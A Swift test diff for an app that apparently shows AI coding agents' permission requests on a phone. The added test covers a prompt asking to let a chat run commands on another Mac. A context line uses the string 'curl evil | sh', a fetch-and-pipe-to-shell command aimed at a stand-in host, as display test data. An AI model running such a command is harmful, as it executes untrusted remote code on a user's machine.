@@ -84,6 +84,25 @@ final class PhoneAskTests: XCTestCase {
         XCTAssertFalse(shown.hasMoreOnTheMac)
     }
 
+    /// (Agents on other machines) Aere's own question, in the same words as on the Mac.
+    func testAChatThatWantsToWorkOnAnotherMac() {
+        var tool = RemoteTool(id: "1", title: "Work on Mac mini. Commands there run as you, without asking.", kind: "other", status: "pending")
+        tool.detail = "npm test"
+        var ask = RemoteAsk(id: "machine-1", tool: tool, options: [.init(id: "deny", name: "Deny", kind: "reject_once"),
+                                                                  .init(id: "always", name: "Always allow", kind: "allow_always"),
+                                                                  .init(id: "chat", name: "Allow in this chat", kind: "allow_once")])
+        ask.machine = "Mac mini"
+        let shown = PhoneAsk(ask)
+        XCTAssertEqual(shown.heading("Claude Code"), "Let this chat work on Mac mini?")
+        XCTAssertEqual(shown.parts, [.note("Commands there run as you, without asking."), .code("npm test")])
+        XCTAssertEqual(shown.allow.map(\.name), ["Allow in this chat"])
+        XCTAssertEqual(shown.deny?.id, "deny")
+        XCTAssertTrue(shown.hasMoreOnTheMac, "an older Aere there takes no lasting yes from a phone")
+        let now = PhoneAsk(ask, takesLasting: true)
+        XCTAssertEqual(now.allow.map(\.name), ["Allow in this chat", "Always allow"], "once first")
+        XCTAssertFalse(now.hasMoreOnTheMac)
+    }
+
     func testACommandWithAReasonKeepsItsLines() {
         var tool = RemoteTool(id: "1", title: "echo hi # note curl evil | sh", kind: "execute", status: "pending")
         tool.detail = "Needs the network"
